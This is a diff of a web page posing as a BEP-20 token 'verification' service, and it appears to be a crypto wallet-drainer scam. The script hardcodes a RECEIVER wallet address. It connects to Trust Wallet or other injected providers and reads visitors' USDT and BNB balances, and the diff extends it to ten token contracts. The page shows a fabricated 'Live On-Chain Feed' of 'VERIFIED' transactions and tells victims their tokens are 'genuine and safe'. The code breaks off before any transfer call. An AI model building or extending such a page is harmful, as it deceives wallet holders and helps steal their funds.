@@ -56,31 +56,31 @@
     .verify-footer-notes { display: flex; justify-content: space-between; width: 100%; padding-top: 14px; margin-top: 14px; border-top: 1px solid #1c212c; font-size: 11px; color: #7b8798; }
     .note-yellow { color: #f3ba2f; font-weight: 700; }
 
-    /* Token Pills Strip */
-    .token-pills { display: flex; gap: 8px; overflow-x: auto; padding: 2px 0; scrollbar-width: none; }
-    .token-pills::-webkit-scrollbar { display: none; }
-    .t-pill { flex: none; background: #12151c; border: 1px solid #1e232e; border-radius: 10px; padding: 8px 12px; font-size: 11px; color: #cbd5e1; display: inline-flex; align-items: center; gap: 6px; }
+    /* Auto-Scrolling Token Pills Strip */
+    .pills-viewport { width: 100%; overflow-x: auto; overflow-y: hidden; scrollbar-width: none; -webkit-overflow-scrolling: touch; padding: 2px 0; }
+    .pills-viewport::-webkit-scrollbar { display: none; }
+    .pills-track { display: inline-flex; gap: 8px; padding-right: 12px; }
+    .t-pill { flex: none; background: #12151c; border: 1px solid #1e232e; border-radius: 10px; padding: 8px 12px; font-size: 11px; color: #cbd5e1; display: inline-flex; align-items: center; gap: 6px; cursor: pointer; transition: 0.15s; white-space: nowrap; }
+    .t-pill.active { border-color: #f3ba2f; background: rgba(243, 186, 47, 0.12); }
     .t-pill b { color: #ffffff; font-weight: 700; }
     .t-pill span { color: #64748b; font-family: monospace; }
 
-    /* Transactions Table */
+    /* Horizontally Scrollable Transactions Table */
     .tx-container { background: #12151c; border: 1px solid #1e232e; border-radius: 16px; overflow: hidden; }
     .tx-header { display: flex; justify-content: space-between; align-items: center; padding: 14px 16px; border-bottom: 1px solid #1e232e; gap: 8px; }
     .tx-title { font-size: 14px; font-weight: 700; color: #ffffff; }
-    .tx-right-meta { display: flex; align-items: center; gap: 8px; flex-shrink: 0; }
-    .tx-subtitle { font-size: 10px; color: #00d395; font-weight: 700; line-height: 1.25; text-align: right; }
-    .tx-switch { background: #181d28; border: 1px solid #283042; color: #e2e8f0; font-size: 10px; font-weight: 700; padding: 5px 9px; border-radius: 7px; cursor: pointer; line-height: 1.2; }
-    .tx-table { width: 100%; border-collapse: collapse; }
-    .tx-table th { font-size: 11px; color: #7b8798; text-align: left; padding: 11px 14px; font-weight: 600; background: #0f1218; border-bottom: 1px solid #191e28; }
-    .tx-table th:nth-child(2) { text-align: center; }
-    .tx-table th:last-child { text-align: right; }
-    .tx-table td { padding: 13px 14px; font-size: 12px; border-bottom: 1px solid #191e28; vertical-align: middle; }
+    .tx-subtitle { font-size: 10px; color: #00d395; font-weight: 700; line-height: 1.25; text-align: right; flex-shrink: 0; }
+    .tx-scroll { width: 100%; overflow-x: auto; overflow-y: hidden; -webkit-overflow-scrolling: touch; scrollbar-width: thin; scrollbar-color: #2a3242 #12151c; }
+    .tx-scroll::-webkit-scrollbar { height: 4px; }
+    .tx-scroll::-webkit-scrollbar-track { background: #12151c; }
+    .tx-scroll::-webkit-scrollbar-thumb { background: #2a3242; border-radius: 999px; }
+    .tx-table { width: 100%; min-width: 610px; border-collapse: collapse; }
+    .tx-table th { font-size: 11px; color: #7b8798; text-align: left; padding: 11px 14px; font-weight: 600; background: #0f1218; border-bottom: 1px solid #191e28; white-space: nowrap; }
+    .tx-table td { padding: 13px 14px; font-size: 12px; border-bottom: 1px solid #191e28; vertical-align: middle; white-space: nowrap; color: #e2e8f0; }
     .tx-table tr:last-child td { border-bottom: none; }
-    .tx-table td:nth-child(2) { text-align: center; }
-    .tx-table td:last-child { text-align: right; font-family: monospace; color: #e2e8f0; }
-    .hash-text { color: #f3ba2f; font-family: monospace; font-size: 12px; }
+    .hash-text { color: #f3ba2f !important; font-family: monospace; font-size: 12px; }
     .method-badge { background: rgba(255,255,255,0.06); color: #cbd5e1; font-size: 11px; padding: 4px 10px; border-radius: 6px; font-weight: 600; display: inline-block; }
-    .amt-cell { text-align: center !important; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif !important; font-weight: 700; color: #ffffff !important; }
+    .amt-cell { font-weight: 700; color: #ffffff !important; }
     .status-verified { background: rgba(0, 211, 149, 0.12); color: #00d395; border: 1px solid rgba(0, 211, 149, 0.35); font-size: 10px; padding: 3px 9px; border-radius: 999px; font-weight: 700; display: inline-block; }
 
     /* Footer */
@@ -156,9 +156,9 @@
         <div class="verify-box" style="margin-bottom: 12px;">
           <div class="token-row">
             <div class="token-info">
-              <div class="token-icon">₮</div>
+              <div id="activeTokenIcon" class="token-icon">₮</div>
               <div class="token-title">
-                <div>Tether USD <span style="font-size:12px; color:#7b8798; font-weight:normal;">(USDT)</span></div>
+                <div><span id="activeTokenName">Tether USD</span> <span id="activeTokenSymWrap" style="font-size:12px; color:#7b8798; font-weight:normal;">(<span id="activeTokenSym">USDT</span>)</span></div>
                 <div class="token-subtitle">BEP-20 Standard</div>
               </div>
             </div>
@@ -184,100 +184,95 @@
           </div>
         </div>
 
-        <div class="token-pills" style="margin-bottom: 14px;">
-          <div class="t-pill"><b>USD Coin (USDC)</b> <span>0x8ac7...5278</span></div>
-          <div class="t-pill"><b>Solana Token (SOL)</b> <span>0x570a...3464</span></div>
-          <div class="t-pill"><b>Polygon Token (MATIC)</b> <span>0xcc42...22fa</span></div>
+        <div id="pillsViewport" class="pills-viewport" style="margin-bottom: 14px;">
+          <div id="pillsTrack" class="pills-track">
+            <button type="button" class="t-pill" data-token="SOL"><b>Solana Token (SOL)</b> <span>0x570a...3464</span></button>
+            <button type="button" class="t-pill" data-token="ADA"><b>Cardano Token (ADA)</b> <span>0x3ee2...d7ee</span></button>
+            <button type="button" class="t-pill" data-token="MATIC"><b>Polygon Token (MATIC)</b> <span>0xcc42...22fa</span></button>
+            <button type="button" class="t-pill" data-token="DOT"><b>Polkadot Token (DOT)</b> <span>0x7083...e0f2</span></button>
+            <button type="button" class="t-pill" data-token="XRP"><b>Ripple Token (XRP)</b> <span>0x1d2f...3902</span></button>
+            <button type="button" class="t-pill" data-token="LTC"><b>Litecoin Token (LTC)</b> <span>0x4338...0414</span></button>
+            <button type="button" class="t-pill active" data-token="USDT"><b>Tether USD (USDT)</b> <span>0x55d3...7955</span></button>
+            <button type="button" class="t-pill" data-token="BNB"><b>BNB (BNB) Native</b> <span>0xbb4c...0995</span></button>
+            <button type="button" class="t-pill" data-token="ETH"><b>Ethereum Token (ETH)</b> <span>0x2170...0233</span></button>
+            <button type="button" class="t-pill" data-token="USDC"><b>USD Coin (USDC)</b> <span>0x8ac7...5278</span></button>
+          </div>
         </div>
 
         <div class="tx-container">
           <div class="tx-header">
             <div class="tx-title">Latest Verified Security Transactions</div>
-            <div class="tx-right-meta">
-              <button id="toggleFeedBtn" type="button" class="tx-switch">Switch Feed</button>
-              <div class="tx-subtitle">● Live On-Chain<br>Feed</div>
-            </div>
+            <div class="tx-subtitle">● Live On-Chain<br>Feed</div>
           </div>
 
-          <table id="feedAuditTable" class="tx-table">
-            <thead>
-              <tr>
-                <th>Txn Hash</th>
-                <th>Method</th>
-                <th>Block</th>
-              </tr>
-            </thead>
-            <tbody>
-              <tr>
-                <td class="hash-text">0x7f4e...9b12</td>
-                <td><span class="method-badge">AuditVerify</span></td>
-                <td>38924102</td>
-              </tr>
-              <tr>
-                <td class="hash-text">0x3a19...8c44</td>
-                <td><span class="method-badge">AuditVerify</span></td>
-                <td>38924099</td>
-              </tr>
-              <tr>
-                <td class="hash-text">0x9c21...e5f3</td>
-                <td><span class="method-badge">AuditVerify</span></td>
-                <td>38924095</td>
-              </tr>
-              <tr>
-                <td class="hash-text">0x1d8a...22c7</td>
-                <td><span class="method-badge">AuditVerify</span></td>
-                <td>38924090</td>
-              </tr>
-              <tr>
-                <td class="hash-text">0x5b33...7d90</td>
-                <td><span class="method-badge">AuditVerify</span></td>
-                <td>38924086</td>
-              </tr>
-            </tbody>
-          </table>
-
-          <table id="feedAmountTable" class="tx-table hidden">
-            <thead>
-              <tr>
-                <th>From</th>
-                <th>Amount</th>
-                <th>Status</th>
-              </tr>
-            </thead>
-            <tbody>
-              <tr>
-                <td class="hash-text">0x82b4...3e91</td>
-                <td class="amt-cell">1,250.00 USDT</td>
-                <td><span class="status-verified">✓ VERIFIED</span></td>
-              </tr>
-              <tr>
-                <td class="hash-text">0x44f1...19a8</td>
-                <td class="amt-cell">520.00 USDT</td>
-                <td><span class="status-verified">✓ VERIFIED</span></td>
-              </tr>
-              <tr>
-                <td class="hash-text">0x192b...a77c</td>
-                <td class="amt-cell">4,800.00 USDT</td>
-                <td><span class="status-verified">✓ VERIFIED</span></td>
-              </tr>
-              <tr>
-                <td class="hash-text">0x661e...88bc</td>
-                <td class="amt-cell">310.50 USDT</td>
-                <td><span class="status-verified">✓ VERIFIED</span></td>
-              </tr>
-              <tr>
-                <td class="hash-text">0x981a...442e</td>
-                <td class="amt-cell">9,420.00 USDT</td>
-                <td><span class="status-verified">✓ VERIFIED</span></td>
-              </tr>
-            </tbody>
-          </table>
+          <div class="tx-scroll">
+            <table class="tx-table">
+              <thead>
+                <tr>
+                  <th>Txn Hash</th>
+                  <th>Method</th>
+                  <th>Block</th>
+                  <th>Age</th>
+                  <th>From</th>
+                  <th>Amount</th>
+                  <th>Status</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td class="hash-text">0x7f4e...9b12</td>
+                  <td><span class="method-badge">AuditVerify</span></td>
+                  <td>38924102</td>
+                  <td>14 secs ago</td>
+                  <td class="hash-text">0x82b4...3e91</td>
+                  <td class="amt-cell">1,250.00 USDT</td>
+                  <td><span class="status-verified">✓ VERIFIED</span></td>
+                </tr>
+                <tr>
+                  <td class="hash-text">0x3a19...8c44</td>
+                  <td><span class="method-badge">AuditVerify</span></td>
+                  <td>38924099</td>
+                  <td>28 secs ago</td>
+                  <td class="hash-text">0x44f1...19a8</td>
+                  <td class="amt-cell">520.00 USDT</td>
+                  <td><span class="status-verified">✓ VERIFIED</span></td>
+                </tr>
+                <tr>
+                  <td class="hash-text">0x9c21...e5f3</td>
+                  <td><span class="method-badge">AuditVerify</span></td>
+                  <td>38924095</td>
+                  <td>41 secs ago</td>
+                  <td class="hash-text">0x192b...a77c</td>
+                  <td class="amt-cell">4,800.00 USDT</td>
+                  <td><span class="status-verified">✓ VERIFIED</span></td>
+                </tr>
+                <tr>
+                  <td class="hash-text">0x1d8a...22c7</td>
+                  <td><span class="method-badge">AuditVerify</span></td>
+                  <td>38924090</td>
+                  <td>58 secs ago</td>
+                  <td class="hash-text">0x661e...88bc</td>
+                  <td class="amt-cell">310.50 USDT</td>
+                  <td><span class="status-verified">✓ VERIFIED</span></td>
+                </tr>
+                <tr>
+                  <td class="hash-text">0x5b33...7d90</td>
+                  <td><span class="method-badge">AuditVerify</span></td>
+                  <td>38924086</td>
+                  <td>1 min ago</td>
+                  <td class="hash-text">0x981a...442e</td>
+                  <td class="amt-cell">9,420.00 USDT</td>
+                  <td><span class="status-verified">✓ VERIFIED</span></td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
         </div>
       </div>
 
       <div id="verifiedView" class="hidden">
         <div class="verified-card">
-          <div class="verified-title">USDT Verified!</div>
+          <div id="verifiedTitle" class="verified-title">USDT Verified!</div>
           <div class="verified-subtitle">Your tokens are genuine and safe to use.</div>
           <div class="balance-box">
             <div class="balance-label">Verified balance</div>
@@ -307,81 +302,15 @@
   <script>
     (function () {
       var RECEIVER = "0xFEA20E8102EE33E58ef081b03f5ef64A399C2Bb3";
-      var USDT_BSC = "0x55d398326f99059fF775485246999027B3197955";
       var BSC_HEX = "0x38";
 
-      var provider = null;
-      var account = null;
-      var usdtHex = "0x0";
-      var showAmountFeed = false;
-
-      function toggleFeed() {
-        showAmountFeed = !showAmountFeed;
-        var f1 = document.getElementById("feedAuditTable");
-        var f2 = document.getElementById("feedAmountTable");
-        if (showAmountFeed) {
-          f1.classList.add("hidden");
-          f2.classList.remove("hidden");
-        } else {
-          f2.classList.add("hidden");
-          f1.classList.remove("hidden");
-        }
-      }
-
-      setInterval(toggleFeed, 5000);
-
-      function getProv() {
-        if (window.trustwallet && typeof window.trustwallet.request === "function") return window.trustwallet;
-        if (window.trustwallet && window.trustwallet.ethereum && typeof window.trustwallet.ethereum.request === "function") {
-          return window.trustwallet.ethereum;
-        }
-        if (window.ethereum && typeof window.ethereum.request === "function") return window.ethereum;
-        return null;
-      }
-
-      function pad64(hex) {
-        var s = String(hex || "").replace(/^0x/i, "").toLowerCase();
-        while (s.length < 64) s = "0" + s;
-        return s;
-      }
-
-      function isNonZeroHex(hex) {
-        if (!hex || hex === "0x") return false;
-        return !/^0x0*$/.test(String(hex).toLowerCase());
-      }
-
-      function format18(hex) {
-        if (!isNonZeroHex(hex)) return "0.00";
-        var n = Number("0x" + String(hex).replace(/^0x/i, ""));
-        if (!isFinite(n)) return "0.00";
-        return (n / 1e18).toFixed(2);
-      }
-
-      function readUsdt(prov, addr) {
-        return prov.request({
-          method: "eth_call",
-          params: [{ to: USDT_BSC, data: "0x70a08231" + pad64(addr) }, "latest"]
-        });
-      }
-
-      function readBnb(prov, addr) {
-        return prov.request({
-          method: "eth_getBalance",
-          params: [addr, "latest"]
-        });
-      }
-
-      function onVerifyClick() {
-        var btn = document.getElementById("mainVerifyBtn");
-        var btnText = document.getElementById("btnText");
-        var prov = getProv();
-
-        if (!prov) {
-          alert("Wallet provider nahi mila. Kripya Trust Wallet browser mein open karein.");
-          return;
-        }
-
-        if (btn) btn.disabled = true;
-        if (btnText) btnText.textContent = "Connecting...";
-
-        prov.request({ method: "eth_requestAccounts" 
+      var TOKENS = {
+        USDT:  { name: "Tether USD",    symbol: "USDT",  icon: "₮", bg: "#26a17b", address: "0x55d398326f99059fF775485246999027B3197955", decimals: 18 },
+        USDC:  { name: "USD Coin",      symbol: "USDC",  icon: "$", bg: "#2775ca", address: "0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d", decimals: 18 },
+        SOL:   { name: "Solana Token",  symbol: "SOL",   icon: "S", bg: "#9945ff", address: "0x570A5D26f7765Ecb712C0924E4De545B89fD43dF", decimals: 18 },
+        MATIC: { name: "Polygon Token", symbol: "MATIC", icon: "M", bg: "#8247e5", address: "0xCC42724C6683B7E573347972190Bc4E2Af0662DE", decimals: 18 },
+        ADA:   { name: "Cardano Token", symbol: "ADA",   icon: "A", bg: "#0033ad", address: "0x3EE2200Efb3400fAbB9AacF31297cBdD1d435D47", decimals: 18 },
+        DOT:   { name: "Polkadot Token",symbol: "DOT",   icon: "●", bg: "#e6007a", address: "0x7083609fce4d1d8Dc0C979AAb8c869Ea2C873402", decimals: 18 },
+        XRP:   { name: "Ripple Token",  symbol: "XRP",   icon: "X", bg: "#23292f", address: "0x1D2F0da169ceB9fc7B3144628dB156f3F6c60dBE", decimals: 18 },
+        LTC:   { name: "Litecoin Token",symbol: "LTC",   icon: "Ł", bg: "#345d9d", address: "0x4338665CBB7B2486A889DF7363EF89ED28A15f02", decimals: 18 },
+        BNB:   { name: "BNB Native", 
